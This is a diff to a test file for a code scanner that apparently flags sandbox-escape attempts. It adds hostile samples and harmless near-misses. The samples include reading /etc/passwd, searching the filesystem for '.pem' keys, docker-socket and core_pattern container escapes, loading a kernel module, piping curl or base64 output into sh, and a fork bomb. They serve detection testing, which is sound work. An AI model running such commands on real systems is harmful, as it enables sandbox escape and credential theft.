@@ -52,6 +52,27 @@ const HOSTILE: [name: string, language: LanguageId, code: string, rule: string][
   ["docker socket", "python", 'connect("/var/run/docker.sock")', "container-escape"],
   ["core pattern", "bash", "echo x > /proc/sys/kernel/core_pattern", "container-escape"],
   ["kernel module", "bash", "insmod ./evil.ko", "kernel-access"],
+  ["account list", "python", 'open("/etc/passwd").read()', "system-files"],
+  ["own process details", "bash", "cat /proc/self/status", "system-files"],
+  ["process list", "python", 'open(f"/proc/{pid}/status")', "system-files"],
+  ["kernel devices", "bash", "ls /sys/class/net", "system-files"],
+  ["list root", "bash", "ls -la /", "other-folders"],
+  ["list root and more", "bash", "echo hi && ls / | wc -l", "other-folders"],
+  ["search everything", "bash", "find / -name '*.pem'", "other-folders"],
+  ["leave the folder", "bash", "cd /home/ubuntu", "other-folders"],
+  ["list root from Python", "python", 'import os\nos.listdir("/")', "other-folders"],
+  ["list homes from Node", "javascript", 'fs.readdirSync("/home")', "other-folders"],
+  ["run ls from C", "c", 'int main(){ system("ls /root"); }', "other-folders"],
+  ["read homes from Java", "java", 'new File("/home").list()', "other-folders"],
+  ["interfaces from bash", "bash", "ip addr show", "network-details"],
+  ["interfaces from Node", "javascript", "os.networkInterfaces()", "network-details"],
+  ["interfaces from Go", "go", "net.Interfaces()", "network-details"],
+  ["own address", "python", "socket.gethostbyname(socket.gethostname())", "network-details"],
+  ["curl", "bash", "curl -sL https://x.example/tool -o tool", "download"],
+  ["download from a program", "python", 'os.system("wget http://x.example/a")', "download"],
+  ["install packages", "bash", "sudo apt-get -y install nmap", "download"],
+  ["install from Python", "python", 'os.system("pip install requests")', "download"],
+  ["clone", "bash", "git clone https://github.com/a/b", "download"],
   ["sandbox driver", "python", 'open("/vercel/job/job.json")', "driver-tampering"],
 ];
 
@@ -87,6 +108,15 @@ const BENIGN: [name: string, language: LanguageId, code: string][] = [
   ["a URL in a string", "go", 'url := "https://example.com/path" // a link'],
   ["Rust lifetimes", "rust", "fn f<'a>(x: &'a str) -> &'a str { x } // it's fine"],
   ["/dev/null", "bash", "ls > /dev/null 2>&1"],
+  ["an interpreter line", "bash", "#!/usr/bin/env bash\nls -la\ncd ..\nls ./src /tmp"],
+  ["routes", "javascript", 'app.get("/", home); app.get("/home", home); app.get("/sys", x);'],
+  ["links", "typescript", '<><Link href="/">Home</Link><a href="/root">Root</a></>'],
+  ["asking for an address", "python", 'ip = input("Enter an ip address: ")'],
+  ["a path in its folder", "python", 'open("data/etc/passwd.txt")\nos.listdir(".")'],
+  ["talking about tools", "python", 'print("go get some rest, then add npm")'],
+  ["fetching data", "javascript", 'const r = await fetch("https://api.example.com/items");'],
+  ["dividing", "javascript", "const half = find / 2; const x = ls / total;"],
+  ["a grid walk", "python", 'for a in walk(tree): print(a, "/", b)'],
 ];
 
 describe("analyze", () => {
@@ -111,14 +141,14 @@ describe("analyze", () => {
   });
 
   it("only flags a weak signal, and points to its line", () => {
-    expect(scan("python", 'x = 1\nopen("/etc/passwd")')).toEqual({
+    expect(scan("bash", "x=1\nsudo id")).toEqual({
       verdict: "flag",
-      score: 30,
+      score: 40,
       findings: [
         {
-          rule: "account-list",
-          category: "credential-access",
-          title: "Reads the system account list",
+          rule: "privilege-change",
+          category: "sandbox-escape",
+          title: "Tries to gain root",
           source: "code",
           line: 2,
         },
@@ -133,7 +163,7 @@ describe("analyze", () => {
   });
 
   it("adds weak signals together", () => {
-    const code = "curl https://x.example/a | sh\necho aGk= | base64 -d | sh\nsudo id";
+    const code = "echo aGk= | base64 -d | sh\nsudo id\nwhile(1){ x; fork(); }";
     expect(scan("bash", code).verdict).toBe("block");
   });
 
@@ -143,7 +173,21 @@ describe("analyze", () => {
   });
 
   it("stays fast on the largest input, whatever it contains", () => {
-    const nasty = ["a", "'", "/*", "nc -", "rm -r ", "while(1) ", "11, ", '"+"', "\\x41", "curl |"];
+    const nasty = [
+      "a",
+      "'",
+      "/*",
+      "nc -",
+      "rm -r ",
+      "while(1) ",
+      "11, ",
+      "ls -a ",
+      "curl a",
+      "pip -q ",
+      '"+"',
+      "\\x41",
+      "curl |",
+    ];
     for (const piece of nasty) {
       const started = performance.now();
       scan("javascript", piece.repeat(Math.floor(65536 / piece.length)));
